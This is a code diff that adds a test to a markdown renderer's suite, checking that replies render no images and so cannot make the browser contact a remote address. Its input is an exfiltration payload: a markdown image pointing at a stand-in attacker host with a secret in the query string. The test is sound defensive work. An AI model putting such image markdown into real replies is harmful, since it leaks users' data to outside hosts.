@@ -36,3 +36,10 @@ test('drops javascript: links but keeps safe links, opening them in a new tab', 
   expect(links[0].getAttribute('target')).toBe('_blank')
   expect(links[0].getAttribute('rel')).toBe('noopener noreferrer')
 })
+
+test('does not render images, so a reply cannot make the browser load a remote address', () => {
+  const html = render('Look: ![a](https://evil.example/x.png?d=SECRET) and ![b](data:image/png;base64,AAAA)')
+
+  expect(html.querySelector('img')).toBeNull()
+  expect(html.innerHTML).not.toContain('evil.example')
+})
